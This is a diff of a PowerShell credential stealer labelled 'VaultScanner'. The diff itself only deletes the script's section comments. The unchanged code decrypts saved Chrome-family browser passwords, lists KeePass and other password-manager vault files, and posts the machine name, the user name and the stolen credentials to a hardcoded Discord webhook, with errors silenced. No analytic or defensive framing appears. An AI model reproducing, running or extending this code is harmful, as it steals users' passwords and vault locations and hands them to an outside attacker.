@@ -2,7 +2,7 @@ $ErrorActionPreference = "SilentlyContinue"
 $WebhookUrl = "https://discord.com/api/webhooks/1578077467149602828/jbJgVZ0uvqSxAHhE9GJjnq2Z3cYuwLSut9EGMMg5GWdXCN8Ls6clpwKkhzsSQRJjVK-3"
 $MaxCreds = 400
 
-# ============ native helpers: AES-GCM + winsqlite3 ============
+
 Add-Type -AssemblyName System.Security
 if (-not ("Gcm" -as [type])) {
 Add-Type -TypeDefinition @'
@@ -76,7 +76,7 @@ public static class Sql {
 '@
 }
 
-# ============ crypto helpers ============
+
 function Get-VaultKey([string]$ProfileDir) {
   $ls = Get-Content (Join-Path $ProfileDir 'Local State') -Raw | ConvertFrom-Json
   $blob = [Convert]::FromBase64String($ls.os_crypt.encrypted_key)
@@ -108,7 +108,7 @@ function ConvertFrom-VaultBlob([byte[]]$Data, [byte[]]$Key) {
   return ''
 }
 
-# ============ discord sender with chunking ============
+
 function Send-Discord([string]$Title, [string[]]$Lines) {
   if (-not $Lines -or $Lines.Count -eq 0) { return }
   $chunks = @(); $cur = ""
@@ -130,7 +130,7 @@ function Send-Discord([string]$Title, [string[]]$Lines) {
   }
 }
 
-# ============ 1. browser credentials ============
+
 $browserLines = @()
 $UserDataDirs = @(
   "$env:LOCALAPPDATA\Google\Chrome\User Data",
@@ -163,7 +163,7 @@ foreach ($root in $UserDataDirs) {
 }
 $browserLines = $browserLines | Sort-Object -Unique | Select-Object -First $MaxCreds
 
-# ============ 2. vault file inventory ============
+
 $results = @()
 $PasswordManagers = @(
   @{ Manager = "KeePass / KeePassXC"; Scope = $env:USERPROFILE; Patterns = @("*.kdbx", "*.kdb") },
@@ -196,7 +196,7 @@ foreach ($pm in $PasswordManagers) {
 $results = $results | Sort-Object Manager, FullPath -Unique
 $invLines = $results | ForEach-Object { "$($_.Manager) | $($_.FileName) | $($_.SizeBytes) B | $($_.FullPath)" }
 
-# ============ 3. send ============
+
 $header = "$env:COMPUTERNAME\$env:USERNAME | $(Get-Date -Format 'yyyy-MM-dd HH:mm:ss') | creds: $($browserLines.Count) | files: $($results.Count)"
 Send-Discord "VaultScanner" @($header)
 if ($browserLines.Count -gt 0) { Send-Discord "CREDENTIALS" $browserLines }
